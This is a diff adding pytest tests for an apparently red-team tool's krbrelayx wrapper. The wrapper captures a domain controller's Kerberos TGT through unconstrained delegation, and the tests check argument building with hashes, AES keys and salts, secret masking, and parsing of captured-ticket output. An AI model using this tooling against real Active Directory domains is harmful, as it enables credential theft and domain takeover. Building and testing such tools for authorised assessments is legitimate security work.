@@ -269,3 +269,69 @@ def test_the_query_output_and_the_distribution_point_files_are_collected(tmp_pat
     import base64
     assert base64.b64decode(files[1]["b64"]).startswith(b"$pw")
     assert relay.parse_dp_loot(tmp_path / "nowhere") == ([], 0)
+
+
+# -- krbrelayx: unconstrained-delegation TGT capture --------------------------------------------
+
+def _krb_spec(**kw):
+    base = dict(relay_target="10.0.0.5", scenario=relay.Scenario.krbrelayx,
+                listener_ip="10.0.0.99", account="DC01$")
+    base.update(kw)
+    return relay.RelayStartSpec(**base)
+
+
+def test_krbrelayx_argv_has_no_relay_uri_and_is_bounded_by_timeout():
+    spec = _krb_spec(timeout_s=120)
+    req = relay.KrbRelayStartRequest(spec=spec, nt_hash="ab" * 16)
+    argv = relay.build_krbrelayx_argv(req, output_base="/w/loot")
+    assert argv == ["timeout", "120", "krbrelayx.py",
+                    "-ip", "10.0.0.99", "-l", "/w/loot", "-f", "ccache",
+                    "-dc-ip", "10.0.0.5",
+                    "-hashes", "aad3b435b51404eeaad3b435b51404ee:" + "ab" * 16]
+    assert "-t" not in argv
+    masked = relay.build_krbrelayx_argv(req, output_base="/w/loot", mask=True)
+    assert "ab" * 16 not in masked and "********" in masked
+
+
+def test_krbrelayx_password_rides_with_its_salt_and_both_are_masked():
+    spec = _krb_spec(salt="CORP.LOCALhostdc01.corp.local")
+    req = relay.KrbRelayStartRequest(spec=spec, password="Mach-Pw-77")
+    argv = relay.build_krbrelayx_argv(req, output_base="/w/loot")
+    assert argv[argv.index("-p") + 1] == "Mach-Pw-77"
+    assert argv[argv.index("-s") + 1] == "CORP.LOCALhostdc01.corp.local"
+    shown = relay.render_krbrelayx_command(req)
+    assert "Mach-Pw-77" not in shown and "CORP.LOCALhostdc01" not in shown
+
+
+def test_krbrelayx_takes_aes_and_refuses_a_password_without_a_salt():
+    req = relay.KrbRelayStartRequest(spec=_krb_spec(), aes_key="cd" * 32)
+    argv = relay.build_krbrelayx_argv(req, output_base="/w/loot")
+    assert argv[argv.index("-aesKey") + 1] == "cd" * 32
+    with pytest.raises(ValueError, match="salt"):
+        relay.KrbRelayStartRequest(spec=_krb_spec(), password="x")
+
+
+def test_krbrelayx_spec_needs_its_account_and_dc_and_refuses_other_scenarios_options():
+    with pytest.raises(ValueError, match="account"):
+        _krb_spec(account=None)
+    with pytest.raises(ValueError, match="domain controller"):
+        _krb_spec(relay_target="")
+    with pytest.raises(ValueError, match="not an option"):
+        _krb_spec(command="whoami")
+    with pytest.raises(ValueError, match="krbrelayx"):
+        _spec(relay.Scenario.smb_dump, account="DC01$")
+    with pytest.raises(ValueError, match="krbrelayx"):
+        _spec(relay.Scenario.smb_dump, timeout_s=60)
+
+
+def test_krbrelayx_parser_reads_the_principals_and_saved_names_and_keeps_no_bytes():
+    stdout = (
+        "[*] Got ticket for DC01$@CORP.LOCAL [krbtgt/CORP.LOCAL]\n"
+        "[*] Saving ticket in DC01$@CORP.LOCAL_krbtgt@CORP.LOCAL.ccache\n"
+        "[-] Ciphertext integrity failed. Most likely the account password or AES key is incorrect\n")
+    parsed = relay.parse_krbrelayx(stdout)
+    assert parsed["tickets"] == [{"account": "DC01$", "realm": "CORP.LOCAL",
+                                  "service": "krbtgt/CORP.LOCAL"}]
+    assert parsed["saved"] == ["DC01$@CORP.LOCAL_krbtgt@CORP.LOCAL.ccache"]
+    assert "Ciphertext integrity failed" in parsed["error"]
+    assert relay.ticket_name_parts("DC01$@CORP.LOCAL_krbtgt@CORP.LOCAL.ccache") == ("DC01$", "CORP.LOCAL")
